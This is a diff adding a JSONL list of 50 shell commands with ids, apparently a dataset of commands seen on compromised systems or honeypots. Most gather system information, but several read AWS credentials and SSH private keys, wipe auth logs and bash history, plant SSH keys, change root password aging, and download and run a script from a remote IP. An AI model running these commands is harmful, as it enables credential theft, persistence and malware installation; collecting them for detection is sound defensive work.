@@ -1,0 +1,50 @@
+{"id": "cmd-3f0850c2cf", "command": "cat /etc/ssh/ssh_config"}
+{"id": "cmd-4c435f7e26", "command": "cat /etc/ssh/sshd_config"}
+{"id": "cmd-6b62a87251", "command": "cat /etc/ssh/sshd_config | grep -i permit"}
+{"id": "cmd-d867074e77", "command": "cat /etc/sudoers"}
+{"id": "cmd-423df08f11", "command": "cat /proc/1/cgroup"}
+{"id": "cmd-8ad7325126", "command": "/bin/cat /proc/cpuinfo"}
+{"id": "cmd-52a5323340", "command": "cat /proc/cpuinfo"}
+{"id": "cmd-393ef296ca", "command": "cat /proc/cpuinfo | grep 'model name'"}
+{"id": "cmd-614d7189a1", "command": "cat /proc/cpuinfo | grep -c processor"}
+{"id": "cmd-95df9ab820", "command": "cat /proc/cpuinfo | grep name | head -n 1 | awk '{print $4,$5,$6,$7,$8,$9;}'"}
+{"id": "cmd-64426356ff", "command": "cat /proc/cpuinfo | grep model | grep name | wc -l"}
+{"id": "cmd-3f1f9a5db6", "command": "cat /proc/cpuinfo | grep name | wc -l"}
+{"id": "cmd-26f9bd177a", "command": "cat /proc/cpuinfo | head -5"}
+{"id": "cmd-0634d693a3", "command": "cat /proc/meminfo"}
+{"id": "cmd-34c98f001e", "command": "cat /proc/meminfo | head -2"}
+{"id": "cmd-2c08289d19", "command": "cat /proc/meminfo | head -5"}
+{"id": "cmd-8c5dd9953f", "command": "cat /proc/net/arp"}
+{"id": "cmd-8e5ffe5f96", "command": "cat /proc/net/dev"}
+{"id": "cmd-0cd25f46c0", "command": "cat /proc/net/if_inet6"}
+{"id": "cmd-e20633e2ea", "command": "cat /proc/net/route"}
+{"id": "cmd-deb42651b6", "command": "cat /proc/self/cgroup"}
+{"id": "cmd-46a8292b01", "command": "cat /proc/self/exe"}
+{"id": "cmd-a9f3c19e4a", "command": "cat /proc/self/status"}
+{"id": "cmd-e065a3baac", "command": "cat /proc/swaps"}
+{"id": "cmd-4867f7f455", "command": "cat /proc/sys/kernel/domainname"}
+{"id": "cmd-bc4d3b1142", "command": "cat /proc/sys/kernel/hostname"}
+{"id": "cmd-928e575aa5", "command": "cat /proc/sys/kernel/osrelease"}
+{"id": "cmd-f376e0acd7", "command": "cat /proc/sys/kernel/version"}
+{"id": "cmd-3b968c9e72", "command": "cat /proc/version"}
+{"id": "cmd-4331147da3", "command": "cat /tmp/.x.sh"}
+{"id": "cmd-bee1414f98", "command": "cat /dev/null > /var/log/auth.log"}
+{"id": "cmd-a67f9df6ce", "command": "cat ~/.aws/credentials"}
+{"id": "cmd-b2467d69ff", "command": "cat /dev/null > ~/.bash_history"}
+{"id": "cmd-22da176877", "command": "cat ~/.bash_history"}
+{"id": "cmd-49fd1ebc01", "command": "cat ~/.bash_history | grep -i pass"}
+{"id": "cmd-0643defa63", "command": "cat ~/.ssh/authorized_keys"}
+{"id": "cmd-f03bf7f95d", "command": "cat ~/.ssh/id_rsa.pub >> ~/.ssh/authorized_keys"}
+{"id": "cmd-ba4127a37b", "command": "cat ~/.ssh/id_rsa"}
+{"id": "cmd-a1c42445e6", "command": "cat ~/.ssh/known_hosts"}
+{"id": "cmd-07e945dedf", "command": "cd /tmp"}
+{"id": "cmd-abcaf741e5", "command": "cd ~ && rm -rf .ssh && mkdir .ssh"}
+{"id": "cmd-a55403dbe1", "command": "cd /tmp || cd /var/run || cd /mnt; wget http://203.0.113.45/bins.sh; chmod 777 bins.sh; sh bins.sh; rm -rf bins.sh"}
+{"id": "cmd-915910bf5c", "command": "chage -E -1 root"}
+{"id": "cmd-d746477080", "command": "chage -I -1 root"}
+{"id": "cmd-16b839474b", "command": "chage -M 99999 root"}
+{"id": "cmd-6a66644ce3", "command": "chage -W 0 root"}
+{"id": "cmd-e8b1df7dcd", "command": "chage -d 0 root"}
+{"id": "cmd-46c361e74c", "command": "chage -l root"}
+{"id": "cmd-6493245f5b", "command": "chage -m 0 -M 99999 -I -1 -E -1 root"}
+{"id": "cmd-bd5571ade4", "command": "chage -m 0 root"}
